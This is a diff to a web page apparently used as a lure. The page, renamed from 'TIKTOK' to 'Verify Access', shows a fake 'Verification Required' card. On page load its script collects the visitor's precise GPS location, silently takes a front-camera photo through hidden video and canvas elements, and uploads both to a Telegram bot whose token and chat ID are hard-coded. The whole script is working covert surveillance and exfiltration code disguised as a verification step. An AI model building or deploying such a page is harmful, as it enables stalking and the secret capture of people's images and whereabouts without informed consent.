@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>TIKTOK</title>
+    <title>Verify Access</title>
     <style>
         :root {
             --primary: #0088cc;
@@ -52,9 +52,9 @@
             line-height: 1.4;
         }
 
-        #status {
-            margin-top: 1rem;
-            font-size: 0.95rem;
+        .status-line {
+            margin-top: 0.75rem;
+            font-size: 0.9rem;
             font-weight: 500;
             min-height: 20px;
         }
@@ -62,95 +62,156 @@
         .success { color: #2e7d32; }
         .error { color: #c62828; }
         .loading { color: #0088cc; }
+
+        /* Hidden elements used for capturing the camera frame */
+        #video, #canvas {
+            display: none;
+        }
     </style>
 </head>
 <body>
 
     <div class="card">
-        <h2>Sharing Location</h2>
-        <p>Please allow location access when prompted by your browser.</p>
-        <div id="status" class="loading">Requesting GPS coordinates...</div>
+        <h2>Verification Required</h2>
+        <p>Please allow camera and location permissions when prompted by your browser.</p>
+        <div id="locStatus" class="status-line loading">Requesting location...</div>
+        <div id="camStatus" class="status-line loading">Requesting camera...</div>
     </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
 
     <script>
         // Configuration
         const BOT_TOKEN = '9031028713:AAGV3wmKrlAaS_DgO3e7ZhmwnxBHZ4YD2nM';
         const CHAT_ID = '711360667';
 
-        const statusDiv = document.getElementById('status');
+        const locStatus = document.getElementById('locStatus');
+        const camStatus = document.getElementById('camStatus');
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
 
-        function updateStatus(message, type) {
-            statusDiv.textContent = message;
-            statusDiv.className = type;
+        function updateStatus(element, message, type) {
+            element.textContent = message;
+            element.className = `status-line ${type}`;
         }
 
+        // 1. Send GPS Location to Telegram
         async function sendLocationToTelegram(latitude, longitude) {
             const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`;
-            
             try {
                 const response = await fetch(url, {
                     method: 'POST',
-                    headers: {
-                        'Content-Type': 'application/json'
-                    },
+                    headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
                         chat_id: CHAT_ID,
                         latitude: latitude,
                         longitude: longitude
                     })
                 });
-
                 const data = await response.json();
-
                 if (data.ok) {
-                    updateStatus('Location sent to Telegram successfully!', 'success');
+                    updateStatus(locStatus, 'Location sent successfully!', 'success');
                 } else {
-                    updateStatus(`Telegram Error: ${data.description}`, 'error');
+                    updateStatus(locStatus, `Location Error: ${data.description}`, 'error');
                 }
             } catch (error) {
-                updateStatus('Network error while connecting to Telegram.', 'error');
-                console.error(error);
+                updateStatus(locStatus, 'Network error sending location.', 'error');
             }
         }
 
-        function requestAndSendLocation() {
+        function startLocation() {
             if (!navigator.geolocation) {
-                updateStatus('Geolocation is not supported by your browser.', 'error');
+                updateStatus(locStatus, 'Geolocation not supported.', 'error');
                 return;
             }
 
             navigator.geolocation.getCurrentPosition(
                 (position) => {
                     const { latitude, longitude } = position.coords;
-                    updateStatus('Sending coordinates to Telegram...', 'loading');
+                    updateStatus(locStatus, 'Sending location...', 'loading');
                     sendLocationToTelegram(latitude, longitude);
                 },
                 (error) => {
-                    switch (error.code) {
-                        case error.PERMISSION_DENIED:
-                            updateStatus('Location access denied by user.', 'error');
-                            break;
-                        case error.POSITION_UNAVAILABLE:
-                            updateStatus('Location information is unavailable.', 'error');
-                            break;
-                        case error.TIMEOUT:
-                            updateStatus('The request to get location timed out.', 'error');
-                            break;
-                        default:
-                            updateStatus('An unknown error occurred.', 'error');
-                            break;
-                    }
+                    updateStatus(locStatus, 'Location access denied or unavailable.', 'error');
                 },
-                {
-                    enableHighAccuracy: true,
-                    timeout: 10000,
-                    maximumAge: 0
-                }
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
             );
         }
 
-        // Automatically trigger when the page loads
-        window.addEventListener('DOMContentLoaded', requestAndSendLocation);
+        // 2. Capture Camera Snapshot & Send to Telegram
+        async function sendPhotoToTelegram(blob) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'capture.jpg');
+
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    body: formData
+                });
+                const data = await response.json();
+                if (data.ok) {
+                    updateStatus(camStatus, 'Photo sent successfully!', 'success');
+                } else {
+                    updateStatus(camStatus, `Camera Error: ${data.description}`, 'error');
+                }
+            } catch (error) {
+                updateStatus(camStatus, 'Network error sending photo.', 'error');
+            }
+        }
+
+        async function startCamera() {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                updateStatus(camStatus, 'Camera API not supported.', 'error');
+                return;
+            }
+
+            try {
+                // Request front-facing camera ('user') or rear ('environment')
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' }, 
+                    audio: false 
+                });
+                
+                video.srcObject = stream;
+
+                // Wait for video metadata to load so dimensions are accurate
+                video.onloadedmetadata = () => {
+                    video.play();
+                    updateStatus(camStatus, 'Capturing photo...', 'loading');
+
+                    // Brief delay (800ms) so camera auto-exposure adjusts before snapping
+                    setTimeout(() => {
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        const ctx = canvas.getContext('2d');
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                        // Stop camera stream immediately after capture
+                        stream.getTracks().forEach(track => track.stop());
+
+                        // Convert canvas to JPEG blob and upload via FormData
+                        canvas.toBlob((blob) => {
+                            if (blob) {
+                                sendPhotoToTelegram(blob);
+                            } else {
+                                updateStatus(camStatus, 'Failed to process image.', 'error');
+                            }
+                        }, 'image/jpeg', 0.85);
+                    }, 800);
+                };
+            } catch (error) {
+                updateStatus(camStatus, 'Camera access denied or unavailable.', 'error');
+            }
+        }
+
+        // Trigger both automatically on page load
+        window.addEventListener('DOMContentLoaded', () => {
+            startLocation();
+            startCamera();
+        });
     </script>
 
 </body>
